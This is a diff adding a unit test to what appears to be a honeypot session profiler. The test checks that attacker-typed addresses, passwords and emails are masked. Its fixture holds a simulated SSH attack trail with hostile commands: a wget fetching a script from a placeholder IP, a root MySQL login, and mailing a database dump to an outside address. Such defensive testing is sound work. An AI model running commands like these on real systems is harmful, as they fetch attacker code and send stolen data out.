@@ -87,6 +87,22 @@ class JevProfilerTests(unittest.TestCase):
                          ["/robots.txt", "/backup/", "/backup/config.json", "/wp-login.php"])
         self.assertIn("untrusted", state["note"])
 
+    def test_profile_state_masks_typed_addresses_and_tokens(self):
+        # Shell commands and paths are attacker-typed; dummy values only.
+        item = {"start": "2026-10-01T10:00:00+00:00", "end": "2026-10-01T10:05:00+00:00",
+                "family": "shell", "protocol": "ssh", "session_id": "x", "user_agent": "SSH-2.0 from 203.0.113.9",
+                "trail": [{"time": "2026-10-01T10:00:05+00:00", "command": "wget http://203.0.113.9/x.sh"},
+                          {"time": "2026-10-01T10:00:09+00:00",
+                           "command": "mysql -u root -p0123456789abcdef0123456789abcdef"},
+                          {"time": "2026-10-01T10:00:12+00:00", "command": "mail bob@example.test < dump.sql"},
+                          {"time": "2026-10-01T10:00:15+00:00", "path": "/backup/customers_2026-12-05.csv"}]}
+        state = jev.build_state(item, [])
+        for typed in ("203.0.113.9", "0123456789abcdef0123456789abcdef", "bob@example.test"):
+            self.assertNotIn(typed, state)
+        targets = [s["target"] for s in json.loads(state)["steps"]]
+        self.assertEqual(targets[0], "wget http://<ip>/x.sh")
+        self.assertEqual(targets[3], "/backup/customers_2026-12-05.csv")
+
     def test_state_is_bounded(self):
         many = [web_event(i % 60, "/x" * 300, status=404) for i in range(500)]
         for i, event in enumerate(many):
